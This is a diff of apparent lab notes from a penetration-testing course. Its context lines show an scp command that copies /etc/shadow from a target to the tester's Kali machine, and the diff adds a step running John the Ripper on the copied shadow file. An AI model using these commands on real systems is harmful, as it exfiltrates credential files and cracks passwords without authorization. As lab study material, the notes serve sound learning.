@@ -27,4 +27,12 @@ Example from lab:
 ```
 scp /etc/shadow student@192.168.73.130:/home/student  
 ```
-*Note: In order to copy the shadow file from target 3 to my kali box, I needed to open port 22 on my kali machine and send the file from target 3 to kali, not vice versa as the root account on target 3 doesn't have a password. To open port 22 on kali linux, run ```sudo systemctl start ssh.socket``` followed by ```sudo systemctl enable ssh.socket```, and ```sudo systemctl status ssh.socket``` to make sure that it's running properly
+*Note: In order to copy the shadow file from target 3 to my kali box, I needed to open port 22 on my kali machine and send the file from target 3 to kali, not vice versa as the root account on target 3 doesn't have a password. To open port 22 on kali linux, run ```sudo systemctl start ssh.socket``` followed by ```sudo systemctl enable ssh.socket```, and ```sudo systemctl status ssh.socket``` to make sure that it's running properly.  
+
+---
+
+## John the Ripper:  
+Once the /etc/shadow file and /etc/passwd files are on the kali machine, run john against each of the files:
+```
+sudo john shadow
+```
